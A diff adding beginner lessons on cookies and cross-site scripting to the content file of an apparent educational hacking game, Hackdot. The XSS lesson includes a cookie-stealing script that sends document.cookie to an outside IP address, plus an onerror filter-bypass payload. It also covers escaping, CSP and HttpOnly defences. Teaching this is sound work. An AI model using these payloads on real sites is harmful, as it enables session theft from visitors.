@@ -233,6 +233,27 @@
       ]
     },
     {
+      "id": "cookies",
+      "title": "Cookies and sessions",
+      "body": "A web server has a bad memory: every page you open is a new question from a stranger. So the site gives your browser a small note, a **cookie**, with a name and a value. The browser sends it back with every page. In the **Browser** app, tap **Cookies** to see them.\n\nAfter a login, the cookie is usually a **session**: a long, random value that means *this visitor has already logged in*. Whoever has the value *is* that user, without any password. Treat it like a key.\n\nCookies live in **your** browser, so you can change them. A site that writes `role=guest` in a cookie and believes whatever comes back has given you the pen. Packing it in base64 doesn't help: that is only another way to write the same thing.\n\n**A good site** only puts a random session in the cookie and keeps the rest on the server. It also marks the cookie **HttpOnly** (scripts on the page can't read it), **Secure** (only sent encrypted) and **SameSite** (not sent from other sites).",
+      "examples": [
+        {
+          "command": "echo Y29sb3VyPWJsdWU= | base64 -d",
+          "description": "Read a value packed in base64"
+        },
+        {
+          "command": "echo -n colour=red | base64",
+          "description": "Pack a new one (-n: no line break at the end)"
+        }
+      ]
+    },
+    {
+      "id": "xss",
+      "title": "Cross-site scripting (XSS)",
+      "body": "A web page can contain **scripts**: small programs in JavaScript that run in the browser of whoever opens the page. They can read the page, change it and send things away.\n\nNow think of a guest book. What you write is shown to every visitor. If the site puts your text straight into the page, and your text is a script, it runs in **their** browsers. That's **cross-site scripting**, or XSS.\n\n**Test it:** write `<b>hello</b>`. If it turns bold, your HTML became part of the page. Then `<script>alert(1)</script>`: a box pops up, and you have proof.\n\n**What it can do:** `document.cookie` is the visitor's cookies, `+` joins texts, and `fetch('http://…')` opens an address. Together: `<script>fetch('http://192.0.2.5/?c=' + document.cookie)</script>` sends the cookies to a web server you control. Every visit there is written in its log, `/var/log/nginx/access.log`.\n\n**Filters:** some sites cut out `<script>`. But scripts can hide in many places. A picture that can't be found runs its `onerror`: `<img src=x onerror=\"alert(1)\">`.\n\n**The fix** is to *escape* text before showing it, so `<` becomes `&lt;` and stays text. A **Content Security Policy** and **HttpOnly** cookies limit the damage if you miss a spot.\n\nThe scripts in Hackdot are only acted out. Doing this on a real site without permission is a crime: the ones who get hurt are its visitors.",
+      "examples": []
+    },
+    {
       "id": "flags",
       "title": "What is a flag?",
       "body": "In Capture The Flag (CTF) games, a flag is a piece of text that proves you solved a challenge. In Hackdot every flag looks like `FLAG{some_secret_text}`.\n\nFlags often swap letters for numbers, like `p4ssw0rd`, so copy them carefully. Upper and lower case don't matter in Hackdot, but the `FLAG{` and `}` parts do.\n\nTip: keep track of anything interesting – passwords, file paths, ideas – in **dotNote**, the notebook on the desktop. Real hackers take notes all the time.",
